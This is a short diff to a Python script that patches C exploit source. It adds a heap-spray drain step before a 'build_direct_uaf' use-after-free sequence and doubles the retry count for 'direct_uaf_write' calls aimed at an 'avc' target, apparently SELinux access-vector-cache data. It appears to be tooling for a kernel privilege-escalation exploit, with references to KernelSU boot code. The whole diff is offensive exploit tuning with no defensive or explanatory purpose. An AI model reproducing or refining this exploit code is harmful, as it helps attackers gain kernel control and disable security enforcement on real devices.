@@ -1408,6 +1408,37 @@ def main():
         die("avc all-cpu block not found")
     text = text.replace(_avc_all_old, _avc_all_new)
 
+    # 1) spray_drain before spray_release+setup (full drain, both)
+    _sd_old2 = (
+        "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
+        "    spray_release();\n"
+        "    spray_setup();\n"
+        "    spray_spread(spray_n, spread_ms, spray_buf);"
+    )
+    _sd_new2 = (
+        "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
+        "    spray_drain();\n"
+        "    spray_release();\n"
+        "    spray_setup();\n"
+        "    spray_spread(spray_n, spread_ms, spray_buf);"
+    )
+    if text.count(_sd_old2) != 1:
+        die("spray_release+setup block not found")
+    text = text.replace(_sd_old2, _sd_new2)
+
+    # 2) avc retry: 4 attempts instead of 2
+    _retry_old = (
+        "            for (int t = 0; t < 2 && !avc_ok; t++) {\n"
+        "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);"
+    )
+    _retry_new = (
+        "            for (int t = 0; t < 4 && !avc_ok; t++) {\n"
+        "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);"
+    )
+    if text.count(_retry_old) != 1:
+        die("avc retry block not found")
+    text = text.replace(_retry_old, _retry_new)
+
     open(path, "w").write(text)
 
     # --- ksu_boot.c: diting defaults + pre-extracted libksud.so ----------
